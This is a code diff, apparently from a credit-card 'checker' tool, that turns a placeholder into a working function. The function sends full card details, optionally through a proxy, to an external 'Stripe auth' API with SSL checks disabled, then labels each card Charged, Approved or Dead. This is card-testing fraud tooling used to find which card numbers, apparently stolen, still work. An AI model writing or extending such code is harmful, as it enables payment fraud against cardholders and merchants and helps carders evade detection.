@@ -706,11 +706,35 @@ async def _legacy_check_authorizenet_card(cc_full: str, proxy_str: str | None = 
 
 
 async def check_stripe_auth_card(cc_full: str, proxy_str: str | None = None) -> dict:
-    # UPCOMING: Stripe publishable-key token surface unsupported on target endpoint; moved to upcoming.
-    return {
-        "status": "Site Error",
-        "message": "UPCOMING GATEWAY (Stripe Auth endpoint upgrade pending)",
-        "card": cc_full,
-        "gateway": "STRIPE AUTH [UPCOMING]",
-        "price": "0.00 USD",
-    }
+    from config import pick_stripe_api
+    api_base = pick_stripe_api()
+    sep = "&" if "?" in api_base else "?"
+    px_q = f"&proxy={quote(proxy_str.strip(), safe='')}" if proxy_str and proxy_str.strip() else ""
+    target_url = f"{api_base}{sep}cc={quote((cc_full or '').strip(), safe='|:')}{px_q}"
+    timeout = aiohttp.ClientTimeout(total=35)
+    try:
+        async with aiohttp.ClientSession(timeout=timeout) as session:
+            async with session.get(target_url, ssl=False) as resp:
+                data = await resp.json(content_type=None)
+        if not isinstance(data, dict):
+            return {"status": "Dead", "message": "Invalid API response", "card": cc_full, "gateway": "STRIPE AUTH", "price": "1.00 USD"}
+        st_raw = str(data.get("status") or "Dead").strip()
+        msg_raw = str(data.get("response") or data.get("message") or st_raw).strip()
+        price_raw = str(data.get("price") or "1").strip()
+        curr_raw = str(data.get("currency") or "USD").strip().upper()
+        st_low = st_raw.lower()
+        if st_low in ("charged", "live", "approved"):
+            norm_st = "Charged" if st_low == "charged" else "Approved"
+        elif st_low in ("declined", "dead"):
+            norm_st = "Dead"
+        else:
+            norm_st = "Site Error"
+        return {
+            "status": norm_st,
+            "message": msg_raw[:180],
+            "card": str(data.get("card") or cc_full),
+            "gateway": "STRIPE AUTH",
+            "price": f"{price_raw} {curr_raw}",
+        }
+    except Exception as exc:
+        return {"status": "Dead", "message": str(exc)[:140] or "Stripe API error", "card": cc_full, "gateway": "STRIPE AUTH", "price": "1.00 USD"}
